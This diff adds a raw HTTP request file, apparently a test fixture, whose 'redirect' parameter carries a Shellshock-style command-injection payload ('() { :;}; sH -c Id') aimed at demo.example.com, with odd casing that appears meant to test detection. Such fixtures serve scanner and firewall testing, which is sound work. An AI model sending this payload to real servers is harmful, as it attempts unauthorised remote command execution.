@@ -1,0 +1,4 @@
+GET /a?redirect=()%20{%20:;};%20sH%20-c%20Id HTTP/1.1
+Host: demo.example.com
+Connection: close
+
